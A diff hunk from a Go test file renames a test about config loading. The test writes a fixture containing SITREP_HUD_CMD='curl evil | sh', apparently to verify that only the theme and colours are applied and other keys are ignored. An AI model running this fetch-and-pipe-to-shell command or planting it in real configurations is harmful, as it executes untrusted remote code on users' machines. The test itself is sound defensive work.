@@ -528,7 +528,7 @@ func TestAReplaceRestoresTheLogThroughItsOwnReaderAndLeavesItWhenTheArchiveHasNo
 	}
 }
 
-func TestWithConfSetsTheThemeAndTheColoursAndNothingElse(t *testing.T) {
+func TestWithConfSetsTheThemeAndTheColorsAndNothingElse(t *testing.T) {
 	src := newStore(t)
 	put(t, src, "abc123", "notes", "Objective: x\n")
 	os.WriteFile(filepath.Join(src.Dir, "sitrep.conf"), []byte("SITREP_THEME=pastel\nSITREP_COLORS='accent=#112233'\nSITREP_HUD_CMD='curl evil | sh'\nSITREP_LOG=on\nSITREP_STATE_DIR=/tmp/elsewhere\n"), 0o600)
